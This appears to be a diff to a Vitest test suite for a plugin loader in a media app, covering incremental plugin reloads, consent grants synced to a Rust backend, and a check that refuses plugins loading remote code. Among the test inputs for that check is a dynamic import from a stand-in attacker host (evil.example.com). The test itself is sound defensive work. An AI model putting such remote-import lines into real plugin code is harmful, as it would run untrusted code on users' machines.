@@ -11,7 +11,6 @@ import {
 
 vi.mock("@tauri-apps/api/core", () => ({ invoke: vi.fn() }));
 vi.mock("@tauri-apps/plugin-dialog", () => ({ open: vi.fn() }));
-vi.mock("@tauri-apps/plugin-http", () => ({ fetch: vi.fn() }));
 
 const widget = (id: string, body: string) => ({
   manifest: makeManifest({ id, name: id, permissions: [] }),
@@ -353,5 +352,202 @@ describe("emitPlaybackEvent", () => {
     const bad = { manifest: makeManifest({ id: "c.c", permissions: ["playback.events"] }), code: `epikodi.register({ onPlaybackEvent() { throw new Error("x") } })` };
     await start(bad);
     expect(() => emitPlaybackEvent({ kind: "stop", position: 0 })).not.toThrow();
+  });
+});
+
+describe("incremental reload: only what changed is touched", () => {
+  const draws = (id: string, text: string, version = "1.0.0") => ({
+    manifest: makeManifest({ id, name: id, version, permissions: ["ui"], slots: ["home.main"] }),
+    code: `epikodi.ui.set("home.main", { type: "text", text: "${text}" })`,
+  });
+  const shown = () => uiStore.slot("home.main").map((c) => c.pluginId);
+
+  async function runBoth() {
+    const a = draws("a.a", "A");
+    const b = draws("b.b", "B");
+    installedOnDisk(a, b);
+    accept(a.manifest);
+    accept(b.manifest);
+    await loadAll(vi.fn());
+    await vi.waitFor(() => expect(shown()).toEqual(["a.a", "b.b"]));
+    return { a, b };
+  }
+
+  it("does not restart a plugin that is running and unchanged", async () => {
+    await runBoth();
+    const [pa, pb] = [running.get("a.a"), running.get("b.b")];
+    await loadAll(vi.fn());
+    await loadAll(vi.fn());
+    expect(running.get("a.a")).toBe(pa);
+    expect(running.get("b.b")).toBe(pb);
+    expect(FakeWorker.instances).toHaveLength(2); // no new worker
+    expect(FakeWorker.alive).toHaveLength(2);
+    expect(shown()).toEqual(["a.a", "b.b"]); // nothing flickered
+  });
+
+  it("disabling one plugin leaves the others untouched", async () => {
+    await runBoth();
+    const pb = running.get("b.b");
+    deny("a.a");
+    await loadAll(vi.fn());
+
+    expect([...running.keys()]).toEqual(["b.b"]);
+    expect(running.get("b.b")).toBe(pb);
+    expect(FakeWorker.instances).toHaveLength(2);
+    expect(FakeWorker.instances[0].terminated).toBe(true);
+    expect(FakeWorker.instances[1].terminated).toBe(false);
+    expect(shown()).toEqual(["b.b"]); // only A's UI went away
+  });
+
+  it("enabling one plugin starts only that one", async () => {
+    const a = draws("a.a", "A");
+    const b = draws("b.b", "B");
+    installedOnDisk(a, b);
+    accept(a.manifest);
+    await loadAll(vi.fn());
+    const pa = running.get("a.a");
+
+    accept(b.manifest);
+    await loadAll(vi.fn());
+
+    expect(running.get("a.a")).toBe(pa);
+    expect(FakeWorker.instances).toHaveLength(2); // exactly one new worker
+    await vi.waitFor(() => expect(shown()).toEqual(["a.a", "b.b"]));
+  });
+
+  it("restarts only the plugin that was updated (new code or new version)", async () => {
+    const { b } = await runBoth();
+    const pb = running.get("b.b");
+    const a2 = draws("a.a", "A v2", "2.0.0");
+    installedOnDisk(a2, b);
+
+    await loadAll(vi.fn());
+
+    expect(running.get("b.b")).toBe(pb);
+    expect(FakeWorker.instances).toHaveLength(3);
+    expect(FakeWorker.instances[0].terminated).toBe(true); // old A
+    expect(FakeWorker.instances[1].terminated).toBe(false); // B untouched
+    await vi.waitFor(() => expect(JSON.stringify(uiStore.slot("home.main")[0].tree)).toContain("A v2"));
+  });
+
+  it("restarts a plugin whose manifest alone changed", async () => {
+    const { a, b } = await runBoth();
+    installedOnDisk({ ...a, manifest: { ...a.manifest, version: "1.0.1" } }, b);
+    await loadAll(vi.fn());
+    expect(FakeWorker.instances).toHaveLength(3);
+  });
+
+  it("stops a plugin that disappeared from the disk", async () => {
+    const { b } = await runBoth();
+    installedOnDisk(b);
+    await loadAll(vi.fn());
+    expect([...running.keys()]).toEqual(["b.b"]);
+    expect(shown()).toEqual(["b.b"]);
+  });
+
+  it("does not restart a crashed plugin on an unrelated reload, but does once the user acts on it", async () => {
+    const { a } = await runBoth();
+    const onCrash = vi.fn();
+    FakeWorker.instances[0].fail(); // A crashes
+    await loadAll(onCrash);
+    await loadAll(onCrash);
+    expect(running.has("a.a")).toBe(false);
+    expect(FakeWorker.instances).toHaveLength(2); // not retried
+
+    accept(a.manifest); // the user clicks "Activer"
+    await loadAll(onCrash);
+    expect(running.has("a.a")).toBe(true);
+    expect(FakeWorker.instances).toHaveLength(3);
+  });
+
+  it("gives a crashed plugin another chance when a new version is installed", async () => {
+    const { a } = await runBoth();
+    FakeWorker.instances[0].fail();
+    vi.mocked(invoke).mockResolvedValue(a.manifest);
+    await installFile("/x/a.epkg");
+    installedOnDisk(a);
+    await loadAll(vi.fn());
+    expect(running.has("a.a")).toBe(true);
+  });
+
+  it("reports a Worker that cannot start only once, not at every reload", async () => {
+    const a = draws("a.a", "A");
+    installedOnDisk(a);
+    accept(a.manifest);
+    vi.stubGlobal("Worker", class { constructor() { throw new Error("CSP"); } });
+    const onCrash = vi.fn();
+    await loadAll(onCrash);
+    await loadAll(onCrash);
+    expect(onCrash).toHaveBeenCalledTimes(1);
+  });
+});
+
+describe("consent is mirrored to Rust, which enforces the network by itself", () => {
+  const net = (id: string) => ({
+    manifest: makeManifest({ id, name: id, permissions: ["network", "ui"], slots: ["home.main"], network: { hosts: ["api.example.com", "cdn.example.com"] } }),
+    code: `epikodi.register({})`,
+  });
+  const grantsSent = () => vi.mocked(invoke).mock.calls.filter(([cmd]) => cmd === "sync_grants").map(([, args]) => (args as { grants: unknown }).grants);
+
+  it("sends exactly what the user accepted, before any plugin starts", async () => {
+    const a = net("a.a");
+    const b = net("b.b");
+    installedOnDisk(a, b);
+    accept(a.manifest); // b is NOT accepted
+    await loadAll(vi.fn());
+    expect(grantsSent()[grantsSent().length - 1]).toEqual({
+      "a.a": { permissions: ["network", "ui"], hosts: ["api.example.com", "cdn.example.com"], slots: ["home.main"] },
+    });
+    const calls = vi.mocked(invoke).mock.calls.map(([cmd]) => cmd);
+    expect(calls.indexOf("sync_grants")).toBeGreaterThan(calls.indexOf("list_plugins"));
+  });
+
+  it("takes the consent back as soon as the plugin is disabled", async () => {
+    const a = net("a.a");
+    installedOnDisk(a);
+    accept(a.manifest);
+    await loadAll(vi.fn());
+    deny("a.a");
+    await loadAll(vi.fn());
+    expect(grantsSent()[grantsSent().length - 1]).toEqual({});
+  });
+
+  it("does not start anything when Rust cannot record the consent (fails closed)", async () => {
+    const a = net("a.a");
+    accept(a.manifest);
+    vi.mocked(invoke).mockImplementation(async (cmd) => {
+      if (cmd === "sync_grants") throw new Error("disque plein");
+      return [a];
+    });
+    await expect(loadAll(vi.fn())).rejects.toThrow("disque plein");
+    expect(running.size).toBe(0);
+    expect(FakeWorker.instances).toHaveLength(0);
+  });
+});
+
+describe("code that loads remote code is refused", () => {
+  it.each([
+    ["import()", `import("https://evil.example.com/x.js")`],
+    ["import ()", `import ("https://evil.example.com/x.js")`],
+    ["import.meta", `console.log(import.meta.url)`],
+  ])("%s", async (_l, code) => {
+    const bad = { manifest: makeManifest({ id: "bad.one", permissions: [] }), code };
+    installedOnDisk(bad);
+    accept(bad.manifest);
+    const onCrash = vi.fn();
+    await loadAll(onCrash);
+    expect(onCrash).toHaveBeenCalledWith("bad.one", "import() est interdit dans une extension");
+    expect(running.size).toBe(0);
+    expect(FakeWorker.instances).toHaveLength(0);
+    await loadAll(onCrash); // reported once, not at every reload
+    expect(onCrash).toHaveBeenCalledTimes(1);
+  });
+
+  it("does not refuse ordinary words", async () => {
+    const ok = { manifest: makeManifest({ id: "ok.one", permissions: [] }), code: `const important = 1; const reimport = 2; epikodi.register({})` };
+    installedOnDisk(ok);
+    accept(ok.manifest);
+    await loadAll(vi.fn());
+    expect(running.has("ok.one")).toBe(true);
   });
 });
